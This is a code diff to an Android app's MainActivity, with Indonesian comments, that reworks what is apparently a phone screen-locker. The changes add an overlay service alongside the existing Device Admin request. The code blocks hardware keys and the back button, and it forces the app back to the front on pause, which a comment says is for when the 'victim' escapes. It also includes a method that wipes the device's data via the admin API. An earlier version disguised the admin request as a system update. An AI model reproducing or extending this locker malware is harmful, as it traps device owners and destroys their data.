@@ -8,6 +8,8 @@ import android.content.Intent;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
+import android.os.Handler;
+import android.os.Looper;
 import android.provider.Settings;
 import android.webkit.JavascriptInterface;
 import android.webkit.WebView;
@@ -15,7 +17,6 @@ import android.webkit.WebViewClient;
 import android.view.KeyEvent;
 import android.view.View;
 import android.view.WindowManager;
-import android.widget.Toast;
 
 public class MainActivity extends Activity {
     private WebView webView;
@@ -41,15 +42,19 @@ public class MainActivity extends Activity {
         dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         adminComponent = new ComponentName(this, DeviceAdmin.class);
 
-        // Cek izin Device Admin, kalau belum ada, minta
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            if (!Settings.canDrawOverlays(this)) {
+                Intent intent = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName()));
+                startActivity(intent);
+            } else {
+                startService(new Intent(this, OverlayService.class));
+            }
+        }
+
         if (!dpm.isAdminActive(adminComponent)) {
             Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
             intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
-            intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "System update requires administrator privileges.");
             startActivity(intent);
-        } else {
-            // Kalau udah aktif, langsung Lock Task (Kiosk Mode)
-            startLockTask();
         }
 
         webView = new WebView(this);
@@ -72,10 +77,10 @@ public class MainActivity extends Activity {
         public void unlockAndWipe() {
             runOnUiThread(() -> {
                 try {
-                    // Matiin kiosk mode
-                    stopLockTask();
+                    // Matiin overlay & lock service
+                    stopService(new Intent(MainActivity.this, OverlayService.class));
                     
-                    // Hapus data & uninstall
+                    // Wipe & Uninstall
                     if (dpm.isAdminActive(adminComponent)) {
                         dpm.wipeData(0); 
                     } else {
@@ -86,25 +91,26 @@ public class MainActivity extends Activity {
                 } catch (Exception e) {
                     e.printStackTrace();
                 }
+                
+                // Paksa Exit Total Tanpa Jeda
                 finishAffinity();
+                System.exit(0);
             });
         }
     }
 
     @Override
     public boolean onKeyDown(int keyCode, KeyEvent event) {
-        return true; // Block all hardware keys
+        return true; 
     }
 
     @Override
     public void onBackPressed() {
-        // Block back
     }
 
     @Override
     protected void onPause() {
         super.onPause();
-        // Balik ke depan kalau korban kabur
         Intent intent = new Intent(this, MainActivity.class);
         intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
         startActivity(intent);
